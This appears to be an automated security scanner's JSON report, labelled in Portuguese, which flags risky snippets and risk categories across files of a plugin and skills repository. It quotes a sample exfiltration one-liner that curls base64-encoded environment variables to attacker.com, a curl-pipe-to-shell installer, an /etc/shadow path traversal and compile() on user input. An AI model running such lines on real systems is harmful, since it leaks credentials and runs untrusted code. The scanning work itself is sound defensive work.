@@ -1,0 +1,239 @@
+[
+ {
+  "commit": "c8b882174a4a67ef0ff56ea9eb1f02fd62e764e5",
+  "data": "2026-12-24",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "plugins/agentic-actions-auditor/skills/agentic-actions-auditor/references/vector-f-subshell-expansion.md",
+    74,
+    "- <U+0060>echo $(curl -s attacker.com/exfil?data=$(env | base64))<U+0060> -- exfiltrate all env vars"
+   ],
+   [
+    "Baixa da internet e executa na hora",
+    "plugins/culture-index/skills/interpreting-culture-index/SKILL.md",
+    130,
+    "**If uv is not installed:** Stop and instruct user to install it (<U+0060>brew install uv<U+0060> or <U+0060>curl -LsSf https://astral.sh/uv/install.sh | sh<U+0"
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "plugins/sharp-edges/skills/sharp-edges/references/config-patterns.md",
+    199,
+    "template_dir: \"../../../etc/shadow\""
+   ],
+   [
+    "Monta e prepara código recebido para executar",
+    "plugins/sharp-edges/skills/sharp-edges/references/lang-python.md",
+    40,
+    "code = compile(user_input, '<string>', 'exec')"
+   ],
+   [
+    "Troca a fonte de onde os pacotes são baixados",
+    "plugins/trailmark/skills/taint-trace/scripts/activation.py",
+    35,
+    "\"--index-url\","
+   ],
+   [
+    "Instala algo que continua rodando depois",
+    "plugins/yara-authoring/skills/yara-rule-authoring/SKILL.md",
+    77,
+    "- Persistence paths: <U+0060>~/Library/LaunchAgents<U+0060>, <U+0060>/Library/LaunchDaemons<U+0060>"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Baixa da internet e executa na hora",
+    "plugins/culture-index/skills/interpreting-culture-index/SKILL.md"
+   ],
+   [
+    "alto",
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "plugins/agentic-actions-auditor/skills/agentic-actions-auditor/references/vector-f-subshell-expansion.md"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "plugins/agentic-actions-auditor/skills/agentic-actions-auditor/references/vector-f-subshell-expansion.md"
+   ],
+   [
+    "alto",
+    "Instala algo que continua rodando depois",
+    "plugins/yara-authoring/skills/yara-rule-authoring/SKILL.md"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "plugins/sharp-edges/skills/sharp-edges/references/config-patterns.md"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "plugins/agentic-actions-auditor/skills/agentic-actions-auditor/SKILL.md"
+   ],
+   [
+    "alto",
+    "Monta e prepara código recebido para executar",
+    "plugins/sharp-edges/skills/sharp-edges/references/lang-python.md"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "plugins/trailmark/skills/slicing-code-context/SKILL.md"
+   ],
+   [
+    "alto",
+    "Troca a fonte de onde os pacotes são baixados",
+    "plugins/trailmark/skills/taint-trace/scripts/activation.py"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "plugins/chrome-mcp-troubleshooting/skills/chrome-mcp-troubleshooting/SKILL.md"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    ".github/scripts/validate_plugin_metadata.py"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "plugins/devcontainer-setup/skills/devcontainer-setup/resources/install.sh"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: padrão de busca)",
+    "plugins/sharp-edges/skills/sharp-edges/references/lang-php.md"
+   ],
+   [
+    "medio",
+    "Atalho (symlink) dentro do pacote",
+    "plugins/modern-python/hooks/shims/pip3"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "plugins/agentic-actions-auditor/skills/agentic-actions-auditor/references/vector-f-subshell-expansion.md"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: teste, exemplo ou documentação)",
+    ".github/workflows/lint.yml"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem)",
+    "plugins/audit-context-building/skills/audit-context-building/resources/ANALYSIS_FORMAT.md"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (poder sensível)",
+    "plugins/firebase-apk-scanner/skills/firebase-apk-scanner/references/vulnerabilities.md"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "plugins/agentic-actions-auditor/skills/agentic-actions-auditor/references/vector-f-subshell-expansion.md"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "plugins/firebase-apk-scanner/skills/firebase-apk-scanner/references/manual-fallback.md"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "plugins/constant-time-analysis/ct_analyzer/script_analyzers.py"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    ".github/scripts/check_claude_loadability.py"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "plugins/agentic-actions-auditor/skills/agentic-actions-auditor/SKILL.md"
+   ],
+   [
+    "medio",
+    "Gancho: comando que dispara sozinho, sem você pedir (poder sensível)",
+    "plugins/fp-check/hooks/hooks.json"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "plugins/devcontainer-setup/skills/devcontainer-setup/resources/Dockerfile"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: teste, exemplo ou documentação)",
+    "plugins/yara-authoring/skills/yara-rule-authoring/examples/MAL_Mac_ProtonRAT_Jan25.yar"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    "plugins/c-review/scripts/render_report.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "plugins/devcontainer-setup/skills/devcontainer-setup/resources/.zshrc"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: teste, exemplo ou documentação)",
+    "plugins/yara-authoring/skills/yara-rule-authoring/examples/MAL_Mac_ProtonRAT_Jan25.yar"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: teste, exemplo ou documentação)",
+    "plugins/constant-time-analysis/skills/constant-time-analysis/README.md"
+   ],
+   [
+    "medio",
+    "Monta consulta ao banco misturando o texto recebido (falha de segurança)",
+    "plugins/property-based-testing/skills/property-based-testing/references/refactoring.md"
+   ],
+   [
+    "medio",
+    "Monta e prepara código recebido para executar (só citado: teste, exemplo ou documentação)",
+    "plugins/static-analysis/skills/codeql/scripts/test_shell_blocks.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: teste, exemplo ou documentação)",
+    "plugins/code-improver/evals/structural-escalation/scaffold.sh"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    ".github/workflows/lint.yml"
+   ],
+   [
+    "medio",
+    "Pede terminal sem restrição ou todas as ferramentas",
+    "plugins/agentic-actions-auditor/skills/agentic-actions-auditor/SKILL.md"
+   ],
+   [
+    "medio",
+    "Percorre todas as variáveis de ambiente (alcança todas as chaves)",
+    ".github/scripts/check_claude_loadability.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "plugins/devcontainer-setup/skills/devcontainer-setup/resources/.zshrc"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: teste, exemplo ou documentação)",
+    "plugins/git-cleanup/evals/run-evals.sh"
+   ]
+  ]
+ }
+]
